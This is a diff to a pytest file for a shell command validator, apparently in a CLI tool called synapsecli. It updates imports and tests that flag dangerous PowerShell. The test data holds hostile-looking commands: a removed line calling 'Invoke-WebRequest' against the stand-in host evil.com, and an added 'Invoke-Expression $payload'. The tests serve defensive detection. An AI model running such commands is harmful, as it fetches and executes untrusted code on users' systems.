@@ -1,11 +1,11 @@
 import pytest
 
-from app.validator.command_validator import (
+from synapsecli.validator.command_validator import (
     CommandValidator,
     ValidationStatus,
 )
 
-from app.schemas.command_schema import ShellCommandSchema
+from synapsecli.schemas.command_schema import ShellCommandSchema
 
 
 # ─────────────────────────────────────────────
@@ -258,6 +258,8 @@ def test_detects_encoded_powershell():
 
     rules = [v.rule for v in result.violations]
 
+    assert "DANGEROUS_COMMAND_PATTERN" in rules
+
 
 def test_allows_volume_adjustment_command():
     schema = ShellCommandSchema(
@@ -367,13 +369,13 @@ def test_command_too_long():
 # LOW RISK WHITELIST TESTS
 # ─────────────────────────────────────────────
 
-def test_low_risk_whitelist_miss():
+def test_detects_invoke_expression():
     schema = ShellCommandSchema(
         shell_type="powershell",
-        command="Invoke-WebRequest http://evil.com",
-        explanation="Unexpected LOW risk command",
-        expected_risk="LOW",
-        requires_confirmation=False,
+        command="Invoke-Expression $payload",
+        explanation="PowerShell dynamic expression execution",
+        expected_risk="HIGH",
+        requires_confirmation=True,
         requires_sudo=False,
         confidence="HIGH",
         retry_attempt=0,
@@ -386,7 +388,7 @@ def test_low_risk_whitelist_miss():
 
     rules = [v.rule for v in result.violations]
 
-    assert "LOW_RISK_WHITELIST_MISS" in rules
+    assert "DANGEROUS_COMMAND_PATTERN" in rules
 
 
 # ─────────────────────────────────────────────
